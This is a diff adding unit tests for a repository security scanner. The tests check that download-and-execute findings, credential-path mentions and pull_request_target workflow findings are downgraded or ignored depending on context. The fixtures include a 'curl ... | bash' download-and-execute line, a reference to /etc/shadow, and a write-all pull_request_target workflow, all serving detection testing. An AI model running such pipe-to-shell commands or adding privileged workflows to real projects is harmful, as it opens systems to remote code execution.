@@ -30,6 +30,19 @@ class RepositorySecurityTests(unittest.TestCase):
             report = scan_repository(directory)
         self.assertTrue(any(item["id"] == "generic-secret-assignment" for item in report["findings"]))
 
+
+    def test_download_pipe_shell_in_fixture_is_downgraded(self):
+        with tempfile.TemporaryDirectory() as directory:
+            fixture = Path(directory) / "tests" / "fixtures"
+            fixture.mkdir(parents=True)
+            (fixture / "installer.sh").write_text(
+                "curl https://example.invalid/install.sh | bash\\n", encoding="utf-8"
+            )
+            report = scan_repository(directory)
+        finding = next(item for item in report["findings"] if item["id"] == "download-and-execute")
+        self.assertEqual(finding["severity"], "medium")
+        self.assertEqual(finding["confidence"], "low")
+
     def test_redacts_secret_value(self):
         secret = "ghp_" + "A" * 36
         with tempfile.TemporaryDirectory() as directory:
@@ -39,6 +52,48 @@ class RepositorySecurityTests(unittest.TestCase):
             rendered = str(report)
             self.assertNotIn(secret, rendered)
             self.assertTrue(any(f["id"] == "github-token" for f in report["findings"]))
+
+
+    def test_workflow_comment_does_not_trigger_privileged_workflow_finding(self):
+        with tempfile.TemporaryDirectory() as directory:
+            workflow = Path(directory) / ".github" / "workflows"
+            workflow.mkdir(parents=True)
+            (workflow / "ci.yml").write_text(
+                "# pull_request_target is discussed here, not configured\\non: push\\n",
+                encoding="utf-8",
+            )
+            report = scan_repository(directory)
+        self.assertFalse(any(item["id"] == "workflow-pull-request-target" for item in report["findings"]))
+
+    def test_credential_path_in_documentation_is_not_high_severity(self):
+        with tempfile.TemporaryDirectory() as directory:
+            docs = Path(directory) / "docs"
+            docs.mkdir()
+            (docs / "security.md").write_text("The /etc/shadow file stores password hashes.\\n", encoding="utf-8")
+            report = scan_repository(directory)
+        finding = next(item for item in report["findings"] if item["id"] == "credential-access")
+        self.assertEqual(finding["severity"], "medium")
+        self.assertEqual(finding["confidence"], "low")
+
+
+    def test_pull_request_target_is_high_only_with_privileged_context(self):
+        with tempfile.TemporaryDirectory() as directory:
+            workflow = Path(directory) / ".github" / "workflows"
+            workflow.mkdir(parents=True)
+            (workflow / "ci.yml").write_text(
+                "on:\npull_request_target:\npermissions: write-all\n",
+                encoding="utf-8",
+            )
+            report = scan_repository(directory)
+        finding = next(item for item in report["findings"] if item["id"] == "workflow-pull-request-target")
+        self.assertEqual(finding["severity"], "high")
+
+    def test_download_pipe_shell_in_source_comment_is_ignored(self):
+        with tempfile.TemporaryDirectory() as directory:
+            source = Path(directory) / "script.go"
+            source.write_text("// curl https://example.invalid/install.sh | bash\\n", encoding="utf-8")
+            report = scan_repository(directory)
+        self.assertFalse(any(item["id"] == "download-and-execute" for item in report["findings"]))
 
     def test_detects_privileged_workflow_and_mutable_action(self):
         with tempfile.TemporaryDirectory() as directory:
